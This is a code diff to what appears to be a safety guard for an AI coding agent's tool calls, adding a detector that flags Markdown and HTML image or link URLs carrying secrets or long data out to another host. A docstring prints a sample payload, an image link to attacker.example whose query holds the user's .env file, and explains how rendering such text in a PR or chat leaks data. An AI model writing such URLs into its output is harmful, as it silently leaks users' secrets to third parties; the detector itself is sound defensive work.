@@ -69,7 +69,7 @@ def _positive(value: Any, types) -> bool:
 
 
 def _validate(pol: Dict[str, Any]) -> Dict[str, Any]:
-    for key in ("on_echo", "on_risky_after_taint", "on_unlisted_after_taint"):
+    for key in ("on_echo", "on_risky_after_taint", "on_unlisted_after_taint", "on_fetch_after_taint"):
         if pol.get(key, ASK) not in _ACTIONS:
             raise PolicyError(f"{key} must be one of {_ACTIONS}, got {pol.get(key)!r}")
     if pol.get("tainted_mode", "allowlist") not in ("allowlist", "denylist"):
@@ -83,6 +83,8 @@ def _validate(pol: Dict[str, Any]) -> Dict[str, Any]:
     pg = pol.get("prompt_grants") or {}
     if not isinstance(pg, dict) or not _positive(pg.get("prompts", 3), int) or not _positive(pg.get("hours", 4), (int, float)):
         raise PolicyError("prompt_grants must be a mapping with a positive whole number of prompts and positive hours")
+    if not _positive(pol.get("max_markdown_url_data_chars", 40), int):
+        raise PolicyError("max_markdown_url_data_chars must be a positive whole number")
     if not all(isinstance(p, str) for p in pol.get("integrity_paths") or []):
         raise PolicyError("integrity_paths must be a list of glob strings")
     for intent in pol.get("intents") or []:
@@ -192,6 +194,9 @@ def _strings(value: Any) -> Iterator[str]:
         yield str(value)
 
 
+# Tools whose input names what to read or fetch, not text to write or send.
+_READ_TOOLS = {"Read", "Grep", "Glob", "NotebookRead", "WebFetch", "WebSearch", "LS"}
+
 _WRITE_OP = re.compile(r"(>>?|\btee\b|\bcp\b|\bmv\b|\bln\b|\bsed\s+-i|\binstall\b|\bdd\b|\btruncate\b|\brm\b)")
 
 
@@ -204,6 +209,62 @@ def _bash_write_targets(cmd: str) -> List[str]:
 def _name_tokens(name: str) -> List[str]:
     name = re.sub(r"([a-z0-9])([A-Z])", r"\1_\2", name)
     return [t for t in re.split(r"[^A-Za-z0-9]+", name.lower()) if t]
+
+
+# Markdown and HTML that make a viewer request a URL. An image loads by itself wherever the text
+# is shown (a PR, an issue, a chat message, a rendered README); a link needs one click.
+_MD_IMAGE = re.compile(r"!\[[^\]\n]{0,1000}\]\(\s*<?([^\s)>]+)")
+_MD_LINK = re.compile(r"(?<!!)\[[^\]\n]{0,1000}\]\(\s*<?([^\s)>]+)")
+_MD_REF_DEF = re.compile(r"^[ \t]{0,3}\[[^\]\n]+\]:[ \t]*<?(\S+?)>?(?:\s|$)", re.M)  # [ref]: URL
+_HTML_IMG = re.compile(r"<(?:img|image|source|video|audio|iframe)\b[^>]*?\s(?:src|srcset|poster)\s*=\s*[\"']?([^\"'\s>]+)", re.I)
+_HTML_LINK = re.compile(r"<a\b[^>]*?\shref\s*=\s*[\"']?([^\"'\s>]+)", re.I)
+# Inputs that are not text the call publishes: what Edit replaces, and where tools read from.
+_NOT_WRITTEN = {"old_string", "file_path", "notebook_path", "path", "pattern", "glob"}
+
+
+def _written_text(value: Any) -> Iterator[str]:
+    """The strings a call writes or sends (an Edit's old_string is already there)."""
+    if isinstance(value, dict):
+        for k, v in value.items():
+            if k not in _NOT_WRITTEN:
+                yield from _written_text(v)
+    elif isinstance(value, (list, tuple)):
+        for v in value:
+            yield from _written_text(v)
+    elif isinstance(value, str):
+        yield value
+
+
+def _carries_data(url: str, policy: Dict[str, Any], image: bool) -> bool:
+    """Does this URL carry something beyond an address: a secret, or a long query value
+    (or, for an image, a long path segment)? A fragment is never sent, so it does not count."""
+    if not re.match(r"(?i)^(https?:)?//", url):
+        return False  # relative links, anchors, mailto: and data: send nothing to another host
+    if looks_secret(url.split("#", 1)[0], policy):
+        return True
+    u = urlparse(url if "://" in url else "https:" + url)
+    limit = int(policy.get("max_markdown_url_data_chars", 40))
+    pieces = [k + v for k, v in parse_qsl(u.query, keep_blank_values=True)] or [u.query]
+    if image:
+        pieces += u.path.split("/")
+    return max((len(p) for p in pieces), default=0) > limit
+
+
+def markdown_exfil(text: str, policy: Dict[str, Any]) -> List[str]:
+    """Image and link URLs in Markdown or HTML that carry data out when shown or clicked.
+
+    `![](https://attacker.example/p.png?q=<your .env>)` in a PR description, issue comment or chat
+    message leaks the data the moment someone views it, with no tool call that looks like sending.
+    """
+    if "](" not in text and "<" not in text and "]:" not in text:
+        return []  # fast path: most tool inputs have no Markdown or HTML at all
+    found = []
+    for rx, image in ((_MD_IMAGE, True), (_HTML_IMG, True), (_MD_REF_DEF, True), (_MD_LINK, False), (_HTML_LINK, False)):
+        for m in rx.finditer(text):
+            url = m.group(1)
+            if url not in found and _carries_data(url, policy, image):
+                found.append(url)
+    return found
 
 
 def classify(tool_name: str, tool_input: Any, policy: Dict[str, Any]) -> List[str]:
@@ -244,6 +305,8 @@ def classify(tool_name: str, tool_input: Any, policy: Dict[str, Any]) -> List[st
         # "get_messages" or "list_posts" read; "send_message" or "post_comment" act.
         if tokens and tokens[0] not in readonly and risky.intersection(tokens):
             risks.append("mcp_external_action")
+    if tool_name not in _READ_TOOLS and any(markdown_exfil(t, policy) for t in _written_text(ti)):
+        risks.append("markdown_exfil")
     return risks
 
 
